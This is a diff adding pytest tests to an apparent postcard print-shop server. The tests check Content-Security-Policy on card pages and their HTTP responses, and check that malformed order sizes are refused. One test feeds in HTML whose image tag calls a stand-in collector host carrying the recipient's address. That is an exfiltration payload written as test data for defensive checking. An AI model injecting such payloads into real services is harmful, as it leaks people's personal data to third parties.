@@ -182,3 +182,32 @@ def test_server_takes_an_order_over_http(tmp_path, order):
     finally:
         server.shutdown()
         server.server_close()
+
+
+def test_card_page_forbids_remote_resources(shop, order, tmp_path):
+    order["frontHTML"] = '<img src="https://collector.invalid/p?a={{to.addressLine1}}">'
+    _, reply = post(shop, order)
+    card = (tmp_path / f"{reply['id']}.html").read_text("utf-8")
+    assert "Content-Security-Policy" in card and "default-src 'none'" in card
+
+
+def test_server_sends_csp_header_with_card(tmp_path, order):
+    server = make_server("127.0.0.1", 0, PrintShop(tmp_path, KEY, "http://print.test"))
+    thread = threading.Thread(target=server.serve_forever, daemon=True)
+    thread.start()
+    try:
+        base = f"http://127.0.0.1:{server.server_address[1]}"
+        _, reply = PrintShop(tmp_path, KEY, base).handle(
+            "POST", CREATE, JSON, json.dumps(order).encode()
+        )
+        with urllib.request.urlopen(f"{base}/cards/{reply['id']}.html", timeout=5) as r:
+            assert "default-src 'none'" in r.headers["Content-Security-Policy"]
+    finally:
+        server.shutdown()
+        server.server_close()
+
+
+@pytest.mark.parametrize("size", [[], {}, None, 6])
+def test_create_order_odd_size_is_refused(shop, order, size):
+    status, reply = post(shop, {**order, "size": size})
+    assert status == 400 and reply["error"]["type"] == "invalid_size", reply
